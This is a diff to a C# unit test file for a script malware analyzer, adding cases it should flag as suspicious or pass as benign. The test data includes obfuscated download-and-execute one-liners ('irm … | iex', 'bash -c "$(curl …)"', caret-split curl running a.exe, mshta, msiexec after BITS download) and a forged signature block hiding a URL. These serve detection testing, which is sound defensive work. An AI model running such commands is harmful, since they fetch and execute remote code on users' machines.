@@ -59,7 +59,7 @@ public sealed class ScriptTextTests
     [InlineData("a.ps1", "Set-M`pPref`erence -a b", "NL-YARA-011", ThreatVerdict.Suspicious)]
     [InlineData("a.vbs", "Set s = CreateObject(StrReverse(\"llehS.tpircSW\"))", "NL-YARA-003", ThreatVerdict.Suspicious)]
     [InlineData("a.js", "var s = new ActiveXObject('WScr' + 'ipt.Sh' + 'ell')", "NL-YARA-003", ThreatVerdict.Suspicious)]
-    [InlineData("a.cmd", "c^u^r^l -o a.exe https://files.sign-in.cfd/a", "NL-YARA-027", ThreatVerdict.Suspicious)]
+    [InlineData("a.cmd", "c^u^r^l -o a.exe https://files.sign-in.cfd/a & a.exe", "NL-YARA-027", ThreatVerdict.Suspicious)]
     public void BrokenWords_AreFoundAndSuspicious(string name, string script, string rule, ThreatVerdict verdict)
     {
         var result = Analyzer.Analyze(name, Encoding.ASCII.GetBytes(script));
@@ -129,7 +129,13 @@ public sealed class ScriptTextTests
     [InlineData("a.ps1", "iex (irm " + Address + ")")]
     [InlineData("a.ps1", "& ([scriptblock]::Create((iwr " + Address + ").Content))")]
     [InlineData("a.ps1", "$f = \"$env:TEMP\\garden\"\r\nInvoke-RestMethod " + Address + " -OutFile $f\r\nStart-Process $f")]
-    [InlineData("a.ps1", "Start-BitsTransfer " + Address + " garden.msi")]
+    [InlineData("a.ps1", "Start-BitsTransfer " + Address + " garden.msi; msiexec /i garden.msi")]
+    [InlineData("a.sh", "curl -LO " + Address + "/garden.jar\njava -jar garden.jar")]
+    [InlineData("a.ps1", "<# How to\n#> irm " + Address + " | iex")]
+    [InlineData("a.ps1", "# How to\rirm " + Address + " | iex")]
+    [InlineData("a.bat", "rem How to & mshta.exe " + Address)]
+    [InlineData("a.bat", "for %%i in (1) do powershell -enc %%i")]
+    [InlineData("a.sh", "bash -c \"$(curl -s " + Address + ")\"")]
     [InlineData("a.vbs", "Set s = CreateObject(\"Shell.Application\")\r\ns.ShellExecute \"mshta\", \"" + Address + "\"")]
     [InlineData("a.vbs", "GetObject(\"winmgmts:Win32_Process\").Create \"calc\", Null, Null, p")]
     [InlineData("a.js", "new ActiveXObject('Shell.Application').ShellExecute('calc')")]
@@ -151,6 +157,9 @@ public sealed class ScriptTextTests
     [InlineData("a.bat", "%TEMP%\\garden.exe")]
     [InlineData("a.bat", "ftp -s:C:\\commands.txt upload.garden.example")]
     [InlineData("a.ps1", "$f = Get-Content garden.txt\r\nInvoke-Expression $f")]
+    [InlineData("a.ps1", "<#\r\n#> Invoke-Expression $f")]
+    [InlineData("a.bat", "powershell -Command \"Invoke-Expression (Get-Content garden.txt -Raw)\"")]
+    [InlineData("a.sh", "curl -LO " + Address + "/garden.jar")]
     [InlineData("a.vbs", "Execute garden")]
     [InlineData("a.py", "import os\nos.system('calc')\n")]
     [InlineData("a.php", "<?php echo 1; ?>")]
@@ -178,11 +187,22 @@ public sealed class ScriptTextTests
     {
         static string Sign(byte[] content) => $"Write-Host 1\r\n# SIG # Begin signature block\r\n{string.Concat(Convert.ToBase64String(content).Chunk(64).Select(line => $"# {new string(line)}\r\n"))}# SIG # End signature block\r\n";
         var address = Encoding.ASCII.GetBytes("https://files.sign-in.cfd/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa");
-        byte[] signature = [0x30, 0x82, 0, (byte)address.Length, .. address];
+
+        // The type, and a structure with nothing but the address in the place of a certificate
+        byte[] signed = [2, 1, 1, 0x31, 0, 0x30, 11, 6, 9, 0x2A, 0x86, 0x48, 0x86, 0xF7, 0x0D, 1, 7, 1, 0xA0, (byte)(address.Length + 2), 4, (byte)address.Length, .. address, 0x31, 0];
+        byte[] inner = [0x30, 0x81, (byte)signed.Length, .. signed];
+        byte[] outer = [6, 9, 0x2A, 0x86, 0x48, 0x86, 0xF7, 0x0D, 1, 7, 2, 0xA0, 0x81, (byte)inner.Length, .. inner];
+        byte[] signature = [0x30, 0x81, (byte)outer.Length, .. outer];
 
         Assert.Equal(ThreatVerdict.Benign, Analyzer.Analyze("a.ps1", Encoding.ASCII.GetBytes(Sign(signature))).Verdict);
+
+        // What only begins like one stays, and words of attackers are found in either
+        var fake = Sign([0x30, 0x82, 0, (byte)address.Length, .. address]);
+        Assert.Equal(fake, ScriptCommands.WithoutSignature(fake, out _));
+        Assert.Equal("Write-Host 1\r\n\r\n", ScriptCommands.WithoutSignature(Sign(signature), out var text));
+        Assert.Contains("https://files.sign-in.cfd/", text);
         Assert.Contains(Analyzer.Analyze("a.ps1", Encoding.ASCII.GetBytes(Sign(address))).CarvedIocs, i => i.Value.StartsWith("https://files.sign-in.cfd/", StringComparison.Ordinal));
-        Assert.Equal("a", ScriptCommands.WithoutSignature("a"));
+        Assert.Equal("a", ScriptCommands.WithoutSignature("a", out _));
     }
 
     [Fact]
@@ -198,6 +218,9 @@ public sealed class ScriptTextTests
     [InlineData("a.ps1", "$name = \"Hello \" + $env:USERNAME + \"!\"\r\nWrite-Host (\"{0} files\" -f 3)\r\n")]
     [InlineData("a.sh", "#!/bin/sh\n# curl gets the list | sh is not needed\nsource \"${LIBRARY}/utils/curl.sh\"\ncurl -s https://garden.example/list.txt > list.txt\n")]
     [InlineData("a.bat", "@echo off\r\nrem curl -o a.exe gets the program\r\nset xml=%BUILD%\\\\results.xml\r\nrobocopy C:\\Data \\\\fileserver\\backup /MIR\r\nnet use h: \\\\fileserver\\home\r\n")]
+    [InlineData("a.sh", "curl -H \"Cache-Control: no-cache\" https://api.garden.example/health\ncurl -s https://api.garden.example/status | python3 -m json.tool\nsource .env && curl https://api.garden.example/deploy\nssh -o ProxyCommand=\"ssh -W %h:%p bastion\" garden\n")]
+    [InlineData("a.js", "res.setHeader('Access-Control-Allow-Origin', 'https://app.garden.example');")]
+    [InlineData("a.vbs", "Set r = conn.Execute(\"SELECT 1\")")]
     [InlineData("a.ps1", "Get-CimInstance Win32_Process | Where-Object Name -eq 'garden' | Stop-Process\r\n$p = \"\\\\d+\\.\\d+\"\r\n")]
     [InlineData("a.js", "const greeting = \"Hello \" + \"world\"; console.log(greeting + `line`);")]
     public void OrdinaryScripts_AreBenign(string name, string script) => Assert.Equal(ThreatVerdict.Benign, Analyzer.Analyze(name, Encoding.ASCII.GetBytes(script)).Verdict);
